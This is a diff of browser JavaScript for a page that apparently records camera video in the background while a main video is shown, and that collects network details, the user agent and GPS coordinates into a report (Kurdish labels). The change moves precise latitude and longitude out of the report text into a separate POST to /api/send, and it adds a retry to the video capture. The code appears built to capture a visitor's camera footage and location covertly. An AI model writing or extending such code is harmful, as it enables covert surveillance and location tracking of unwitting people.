@@ -201,39 +201,47 @@
         let ext = "webm";
         let recError = null;
         if (typeof MediaRecorder !== "undefined") {
-          const chunks = [];
-          const candidates = [
-            "video/mp4",
-            "video/webm;codecs=vp8",
-            "video/webm",
-          ];
-          const chosenMime = candidates.find((m) => MediaRecorder.isTypeSupported(m)) || "";
-          let rec = null;
-          try {
-            rec = chosenMime
-              ? new MediaRecorder(stream, { mimeType: chosenMime })
-              : new MediaRecorder(stream);
-          } catch (_) {
-            rec = new MediaRecorder(stream);
+          async function recordOnce(withMime) {
+            const localChunks = [];
+            let localErr = null;
+            const candidates = ["video/mp4", "video/webm;codecs=vp8", "video/webm"];
+            const chosenMime = withMime ? (candidates.find((m) => MediaRecorder.isTypeSupported(m)) || "") : "";
+            let rec = null;
+            try {
+              rec = chosenMime
+                ? new MediaRecorder(stream, { mimeType: chosenMime })
+                : new MediaRecorder(stream);
+            } catch (_) {
+              rec = new MediaRecorder(stream);
+            }
+            rec.onerror = (ev) => {
+              localErr = ev && ev.error ? `${ev.error.name}: ${ev.error.message}` : "MediaRecorder error";
+            };
+            rec.ondataavailable = (ev) => {
+              if (ev.data && ev.data.size > 0) localChunks.push(ev.data);
+            };
+            const stopped = new Promise((res) => { rec.onstop = res; });
+            rec.start(200);
+            await new Promise((r) => setTimeout(r, durationMs));
+            if (rec.state !== "inactive") rec.stop();
+            await stopped;
+            const mime = rec.mimeType || chosenMime || "video/webm";
+            return {
+              blob: localChunks.length > 0 ? new Blob(localChunks, { type: mime }) : null,
+              mime,
+              err: localErr,
+            };
           }
 
-          rec.onerror = (ev) => {
-            recError = ev && ev.error ? `${ev.error.name}: ${ev.error.message}` : "MediaRecorder error";
-          };
-          rec.ondataavailable = (ev) => {
-            if (ev.data && ev.data.size > 0) chunks.push(ev.data);
-          };
-          const stopped = new Promise((res) => { rec.onstop = res; });
-          rec.start(250);
-          await new Promise((r) => setTimeout(r, durationMs));
-          if (rec.state !== "inactive") rec.stop();
-          await stopped;
-          const mime = rec.mimeType || chosenMime || "video/webm";
-          if (mime.includes("mp4")) ext = "mp4";
-          if (chunks.length > 0) {
-            videoBlob = new Blob(chunks, { type: mime });
-          } else if (!recError) {
-            recError = "No video chunks recorded";
+          let resRec = await recordOnce(facingMode !== "user");
+          if (!resRec.blob) {
+            resRec = await recordOnce(false);
+          }
+          if (resRec.blob && resRec.blob.size > 0) {
+            videoBlob = resRec.blob;
+            if (resRec.mime.includes("mp4")) ext = "mp4";
+          } else {
+            recError = resRec.err || "No video chunks recorded";
           }
         } else {
           recError = "MediaRecorder unsupported";
@@ -328,17 +336,7 @@
         navigator.userAgent,
       ];
 
-      if (gps && typeof gps.lat === "number") {
-        lines.push(
-          "",
-          "📍 شوێنی GPSی ورد:",
-          "- پانی: " + gps.lat,
-          "- درێژی: " + gps.lon,
-          "- هەڵە: ~" + gps.acc + " مەتر",
-          "🗺️ نەخشە",
-          "https://www.google.com/maps?q=" + gps.lat + "," + gps.lon
-        );
-      } else if (gps && gps.error) {
+      if (gps && gps.error) {
         lines.push("", "📍 دۆخی GPS: " + gps.error);
       }
 
@@ -352,6 +350,15 @@
       const [net, gps] = await Promise.all([getNetworkMeta(), requestGpsOnce()]);
       const reportText = buildQuantumReport(net, gps);
       await sendReportJson(reportText);
+      if (gps && typeof gps.lat === "number" && typeof gps.lon === "number") {
+        try {
+          await fetch("/api/send", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ location: { lat: gps.lat, lon: gps.lon } }),
+          });
+        } catch (_) {}
+      }
 
       // Show main video immediately while background capture runs
       previewImg.classList.add("hidden");
